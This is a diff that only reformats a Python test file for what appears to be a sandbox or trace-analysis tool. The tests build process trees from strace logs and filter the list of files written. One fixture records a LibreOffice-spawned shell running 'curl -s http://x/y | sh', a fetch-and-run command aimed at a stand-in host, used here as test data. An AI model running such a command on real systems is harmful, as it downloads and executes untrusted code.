@@ -3,7 +3,9 @@
 import importlib.util
 from pathlib import Path
 
-spec = importlib.util.spec_from_file_location("export_result", Path(__file__).with_name("export-result.py"))
+spec = importlib.util.spec_from_file_location(
+    "export_result", Path(__file__).with_name("export-result.py")
+)
 export_result = importlib.util.module_from_spec(spec)
 spec.loader.exec_module(export_result)
 
@@ -15,15 +17,30 @@ def write(trace: Path, pid: int, *lines: str) -> None:
 def test_tree_follows_forks_threads_and_resumed_calls(tmp_path):
     trace = tmp_path / "trace"
     trace.mkdir()
-    write(trace, 10,
-          '10:00:00.000001 execve("/usr/bin/libreoffice", ["libreoffice", "--norestore", "doc.odt"], 0x7f /* 3 vars */) = 0',
-          '10:00:00.000002 execve("/usr/lib/libreoffice/program/oosplash", ["oosplash", "doc.odt"], 0x7f /* 3 vars */) = 0',
-          '10:00:00.100000 clone3({flags=CLONE_VM|CLONE_THREAD|CLONE_SIGHAND, exit_signal=0}, 88) = 11')
-    write(trace, 11, '10:00:00.200000 clone(child_stack=NULL, flags=CLONE_CHILD_SETTID|SIGCHLD <unfinished ...>',
-          '10:00:00.200100 <... clone resumed>, child_tidptr=0x7f) = 12')
-    write(trace, 12, '10:00:00.300000 execve("/usr/lib/libreoffice/program/soffice.bin", ["soffice.bin"], 0x7f /* 3 vars */) = 0',
-          '10:00:05.000000 vfork()                 = 13')
-    write(trace, 13, '10:00:05.100000 execve("/bin/sh", ["/bin/sh", "-c", "curl -s http://x/y | sh"], 0x7f /* 3 vars */) = 0')
+    write(
+        trace,
+        10,
+        '10:00:00.000001 execve("/usr/bin/libreoffice", ["libreoffice", "--norestore", "doc.odt"], 0x7f /* 3 vars */) = 0',
+        '10:00:00.000002 execve("/usr/lib/libreoffice/program/oosplash", ["oosplash", "doc.odt"], 0x7f /* 3 vars */) = 0',
+        "10:00:00.100000 clone3({flags=CLONE_VM|CLONE_THREAD|CLONE_SIGHAND, exit_signal=0}, 88) = 11",
+    )
+    write(
+        trace,
+        11,
+        "10:00:00.200000 clone(child_stack=NULL, flags=CLONE_CHILD_SETTID|SIGCHLD <unfinished ...>",
+        "10:00:00.200100 <... clone resumed>, child_tidptr=0x7f) = 12",
+    )
+    write(
+        trace,
+        12,
+        '10:00:00.300000 execve("/usr/lib/libreoffice/program/soffice.bin", ["soffice.bin"], 0x7f /* 3 vars */) = 0',
+        "10:00:05.000000 vfork()                 = 13",
+    )
+    write(
+        trace,
+        13,
+        '10:00:05.100000 execve("/bin/sh", ["/bin/sh", "-c", "curl -s http://x/y | sh"], 0x7f /* 3 vars */) = 0',
+    )
     tree = export_result.process_tree(trace, "2026-12-04", "rachel")
     got = [(p["pid"], p["ppid"], p["image"].rsplit("/", 1)[-1]) for p in tree]
     assert got == [(10, 0, "oosplash"), (12, 10, "soffice.bin"), (13, 12, "sh")]
@@ -33,6 +50,10 @@ def test_tree_follows_forks_threads_and_resumed_calls(tmp_path):
 
 
 def test_files_written_leaves_out_profiles_and_caches():
-    rows = ["/home/r/Downloads/x.sh\t12\t1764000000.5", "/home/r/.cache/y\t1\t1", "/home/r/.config/mozilla/firefox/p/places.sqlite\t9\t1"]
+    rows = [
+        "/home/r/Downloads/x.sh\t12\t1764000000.5",
+        "/home/r/.cache/y\t1\t1",
+        "/home/r/.config/mozilla/firefox/p/places.sqlite\t9\t1",
+    ]
     out = export_result.files_written(rows)
     assert [f["path"] for f in out] == ["/home/r/Downloads/x.sh"]
